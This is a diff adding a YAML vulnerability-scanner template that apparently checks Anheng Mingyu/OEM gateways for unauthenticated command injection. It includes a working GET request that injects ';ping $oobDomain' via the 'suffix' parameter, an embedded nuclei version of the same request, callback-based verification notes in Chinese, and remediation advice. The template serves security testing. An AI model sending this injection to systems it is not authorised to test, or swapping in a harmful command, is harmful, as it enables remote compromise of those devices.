@@ -1,0 +1,77 @@
+Id:
+VulnIde: 'vuln-Tss-0098-2'
+Name: 'oem厂商-aaa_portal_auth_wchat_submit-远程命令执行_poc_anheng-mingyu-rce-aaa_portal_auth_wchat_submit'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/webui/?g=aaa_portal_auth_wchat_submit&suffix=;ping%20$oobDomain%20-nc%202'
+    Headers: |-
+      matchers: 
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ''
+    OobWaitMs: 10000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-74'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】oem厂商-aaa_portal_auth_wchat_submit-远程命令执行_poc_anheng-mingyu-rce-aaa_portal_auth_wchat_submit
+
+  id: anheng-mingyu-rce-aaa_portal_auth_wchat_submit
+
+  info:
+  name: anheng-mingyu-rce-aaa_portal_auth_wchat_submit
+  author: msk
+  severity: critical
+
+  http:
+  - raw:
+  - |+
+  GET /webui/?g=aaa_portal_auth_wchat_submit&suffix=;ping%20{{interactsh-url}}%20-nc%202 HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/116.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Upgrade-Insecure-Requests: 1
+  Sec-Fetch-Dest: document
+  Sec-Fetch-Mode: navigate
+  Sec-Fetch-Site: none
+  Sec-Fetch-User: ?1
+  Te: trailers
+  Connection: close
+  Content-Length: 0
+
+  matchers:
+  - type: word
+  part: interactsh_protocol
+  words:
+  - "dns"
+
+
+
+
+  oem厂商-aaa_portal_auth_wchat_submit-远程命令执行_poc.yaml
+  【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+  【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+  【原语料域名】语料使用占位域名（已替换）
+  【语料来源】xsssql（xsssql/aid-2661）
+Solution: |-
+  禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
